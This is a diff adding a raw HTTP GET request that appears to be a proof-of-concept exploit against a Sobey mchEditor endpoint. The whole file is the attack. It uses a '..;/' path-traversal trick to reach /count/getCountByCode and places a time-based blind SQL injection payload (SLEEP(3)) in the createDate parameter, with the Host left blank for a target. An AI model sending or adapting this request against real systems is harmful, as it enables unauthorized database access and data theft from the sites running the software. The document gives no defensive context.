@@ -1,0 +1,5 @@
+GET /sobey-mchEditor/js/..;/count/getCountByCode?createDate=1%27+AND+%28SELECT+6067+FROM+%28SELECT%28SLEEP%283%29%29%29ZuGP%29+AND+%27SlgF%27%3D%27SlgF&orderType=1&status=1&userCode=1&siteCode=1&token=1 HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/113.0.5672.93 Safari/537.36
